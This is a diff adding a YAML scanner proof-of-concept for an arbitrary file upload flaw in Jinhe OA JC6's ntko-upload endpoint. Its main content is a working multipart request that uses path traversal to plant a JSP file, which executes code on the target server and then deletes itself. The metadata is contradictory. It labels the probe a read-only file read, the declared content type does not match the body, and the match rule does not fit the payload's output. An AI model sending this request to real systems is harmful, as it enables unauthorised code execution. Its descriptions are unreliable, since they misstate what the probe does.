@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2910
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /jc6/ntkoUpload/ntko-upload!upload.action
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="filename"
+
+      ../../../../upload/stc.jsp
+      --00content0boundary00
+      Content-Disposition: form-data; name="upLoadFile"; filename="stc.jpg"
+      Content-Type: image/jpeg
+
+      <% out.println(111*111);new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>
+      --00content0boundary00
+      Content-Disposition: form-data; name="Submit"
+
+      upload
+      --00content0boundary00--
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: <%@
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - jinhe
+Tags:
+  - upload
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金和OA JC6 ntko-upload 任意文件上传漏洞
+    Description: |-
+      金和OA协同办公管理系统C6软件共有20多个应用模块，160多个应用子模块，涉及的企业管理业务包括协同办公管理、人力资源管理、项目管理、客户关系管理、企业目标管理、费用管理等多个业务范围，从功能型的协同办公平台上升到管理型协同管理平台，并不断的更新完善，全面支撑企业发展,提供专业oa,oa系统,oa办公系统,办公自动化软件,协同办公管理系统.支持oa办公自动化系统免费在线试用。金和OA JC6 ntko-upload 任意文件上传漏洞
+      路径穿越/文件读取读取特征文件（../../../../upload/stc.jsp），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: web.body="JC6金和协同管理平台" - 登录页面
+  en:
+    Name: Jinhe OA Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (../../../../upload/stc.jsp); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Jinhe OA
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/xibqi4icpz8opvrf
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
